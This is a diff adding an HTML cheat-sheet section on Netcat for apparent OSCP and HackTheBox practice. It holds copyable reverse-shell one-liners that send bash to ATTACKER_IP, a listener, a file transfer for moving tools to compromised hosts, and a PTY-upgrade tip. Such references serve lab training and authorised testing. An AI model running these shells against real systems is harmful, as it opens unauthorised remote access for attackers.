@@ -1,0 +1,45 @@
+<section class="tool-section" id="netcat" data-category="Reconnaissance">
+  <div class="section-header">
+    <div class="section-icon">🔌</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Reconnaissance & Enumeration</div>
+      <h1 class="section-title">Netcat (nc)</h1>
+      <div class="section-desc">The "TCP/IP Swiss Army knife" — reads and writes data across network connections. Essential for shells, port scanning, file transfer, and pivoting.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span><span class="badge badge-htb">HTB</span></div>
+    </div>
+  </div>
+  <div class="subsection">
+    <div class="subsection-title">Listeners & Reverse Shells</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="nc -lvnp 4444" data-desc="Start a listening reverse shell handler">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Reverse Shell Listener</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'nc -lvnp 4444')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nc -lvnp 4444</div><div class="cmd-desc">Start listener on port 4444. <code>-l</code> listen, <code>-v</code> verbose, <code>-n</code> no DNS, <code>-p</code> port. Your go-to for catching reverse shells.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="nc -e /bin/bash ATTACKER_IP 4444" data-desc="Send bash shell back to attacker (Linux)">
+        <div class="cmd-card-header"><span class="cmd-label">Reverse Shell (Linux Target)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'nc -e /bin/bash ATTACKER_IP 4444')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nc -e /bin/bash ATTACKER_IP 4444</div><div class="cmd-desc">Execute bash and pipe it to attacker. Requires <code>-e</code> flag support (OpenBSD nc doesn't have it — use mkfifo method).</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc ATTACKER_IP 4444 >/tmp/f" data-desc="Reverse shell without -e flag (mkfifo)">
+        <div class="cmd-card-header"><span class="cmd-label">mkfifo Reverse Shell</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc ATTACKER_IP 4444 >/tmp/f')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc ATTACKER_IP 4444 >/tmp/f</div><div class="cmd-desc">Works on all nc versions. Creates a named pipe (FIFO) to simulate bidirectional communication.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="nc -nv 10.10.10.10 80" data-desc="Connect to a port (banner grab)">
+        <div class="cmd-card-header"><span class="cmd-label">Banner Grab / Connect</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'nc -nv 10.10.10.10 80')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nc -nv 10.10.10.10 80</div><div class="cmd-desc">Connect to port 80. Type HTTP requests manually: <code>GET / HTTP/1.1</code>. Good for banner grabbing on any TCP service.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection">
+    <div class="subsection-title">File Transfer</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="# Receiver:\nnc -lvnp 4444 > received_file\n# Sender:\nnc -nv RECEIVER_IP 4444 < file_to_send" data-desc="Transfer files with netcat">
+        <div class="cmd-card-header"><span class="cmd-label">File Transfer</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'# Receiver:\nnc -lvnp 4444 > received_file\n# Sender:\nnc -nv RECEIVER_IP 4444 < file_to_send')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code"># Receiver:
+nc -lvnp 4444 &gt; received_file
+# Sender:
+nc -nv RECEIVER_IP 4444 &lt; file_to_send</div><div class="cmd-desc">Simple file transfer. No encryption. Good for moving tools to compromised machines without SCP.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="alert alert-tip"><span class="alert-icon">💡</span><span>After catching a shell, upgrade to a PTY: <code>python3 -c 'import pty;pty.spawn("/bin/bash")'</code> then Ctrl+Z → <code>stty raw -echo; fg</code> → <code>export TERM=xterm</code></span></div>
+</section>
